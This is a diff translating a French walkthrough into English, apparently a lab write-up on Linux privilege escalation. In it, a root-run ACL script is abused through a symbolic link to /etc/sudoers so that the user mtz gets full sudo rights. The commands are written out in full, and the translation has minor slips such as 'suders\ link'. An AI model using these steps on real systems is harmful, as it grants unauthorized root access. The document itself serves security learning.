@@ -2,9 +2,9 @@
 icon: terminal
 ---
 
-# Sudo ACL / lien symbolique - Élévation de privilèges Linux
+# Sudo ACL / symbolic link - Linux Privilege Escalation
 
-En exécutant la commande `sudo -l`, on découvre que nous avons la possibilité d'exécuter un script en tant que **root**.
+By running the `sudo -l` command, we discover that we can run a script as **root**.
 
 ```bash
 sudo -l
@@ -12,23 +12,23 @@ sudo -l
 
 <figure><img src="../../.gitbook/assets/image (2252).png" alt=""><figcaption></figcaption></figure>
 
-Ce script Bash modifie les permissions d'accès d'un utilisateur sur un fichier spécifique en utilisant les ACL, après avoir vérifié la validité du chemin et que la cible est bien un fichier.
+This Bash script modifies user access permissions on a specific file using ACLs, after checking the path validity and the target is a file.
 
 <figure><img src="../../.gitbook/assets/image (2246).png" alt=""><figcaption></figcaption></figure>
 
 <figure><img src="../../.gitbook/assets/image (2247).png" alt=""><figcaption></figcaption></figure>
 
-Finalement, accordons à l'utilisateur mtz les droits de lecture et écriture sur le fichier
+Finally, let's grant the mtz user the read and write rights on the file
 
 ```bash
 sudo /opt/acl.sh mtz rw /etc/sudoers
 ```
 
-Une erreur se produit car le fichier doit être situé dans notre répertoire `/home/mtz`
+An error occurs because the file must be located in our `/home/mtz` directory
 
 <figure><img src="../../.gitbook/assets/image (2248).png" alt="" width="535"><figcaption></figcaption></figure>
 
-Pour résoudre une solution de contournement pourrait être de créer un lien symbolique d'un fichier système vers le répertoire `/home/mtz/` et d'exécuter le script sur ce lien.
+To resolve a bypass solution could be to create a symbolic link from a system file to the `/home/mtz/` directory and run the script on that link.
 
 ```bash
 ln -s /etc/sudoers /home/mtz/sudoers_link
@@ -37,7 +37,7 @@ sudo /opt/acl.sh mtz rw /home/mtz/sudoers_link
 
 <figure><img src="../../.gitbook/assets/image (2249).png" alt=""><figcaption></figcaption></figure>
 
-Nous devons modifier le fichier "sudoers\_link", ce qui mettra à jour le fichier sudoers, pour donner tous les droits à l'utilisateur mtz.
+We need to modify the file "suders\ link", which will update the sudoers file, to give all rights to the mtz user.
 
 ```bash
 mtz ALL=(ALL:ALL) ALL
